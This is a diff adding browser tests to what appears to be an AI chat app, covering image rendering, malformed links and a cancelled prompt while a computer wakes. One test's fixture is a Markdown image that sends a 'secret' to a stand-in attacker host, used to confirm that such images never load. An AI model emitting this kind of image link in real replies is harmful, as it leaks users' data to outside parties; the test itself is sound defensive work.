@@ -272,3 +272,32 @@ test("new replies follow the bottom but do not pull the reader away from older m
   await page.getByRole("button", { name: "Jump to latest" }).click();
   await expect(page.getByRole("button", { name: "Jump to latest" })).toHaveCount(0);
 });
+
+test("Markdown images never load remote content", async ({ page }) => {
+  await modelChat(page, ["Before ![leak](https://attacker.example/x?d=secret) after"]);
+  const message = page.getByTestId("message-assistant");
+  await expect(message).toContainText("Before");
+  await expect(message.locator("img")).toHaveCount(0);
+});
+
+test("a malformed link does not blank the app", async ({ page }) => {
+  await setup(page);
+  await page.goto("/#/work/%E0%A4%A");
+  await expect(page.getByTestId("open-drawer")).toBeVisible();
+  await page.goto("/#/files/%");
+  await expect(page.getByTestId("open-drawer")).toBeVisible();
+});
+
+test("leaving while the computer wakes does not send the prompt later", async ({ page }) => {
+  const mock = newAgentMock({ createFailures: [{ status: 503, code: "pc_offline", message: "offline" }] });
+  const { hub } = await setup(page, mock, "offline");
+  await page.goto("/#/");
+  await page.getByLabel("Message").fill("Never send this");
+  await page.getByRole("button", { name: "Send" }).click();
+  await expect(page.getByRole("status")).toContainText("Waking your computer");
+  await page.goto("/#/computer");
+  hub.state = "online-ready";
+  // The wake loop polls once a second, so this outlasts a surviving loop.
+  await page.waitForTimeout(2500);
+  expect(mock.created).toHaveLength(1);
+});
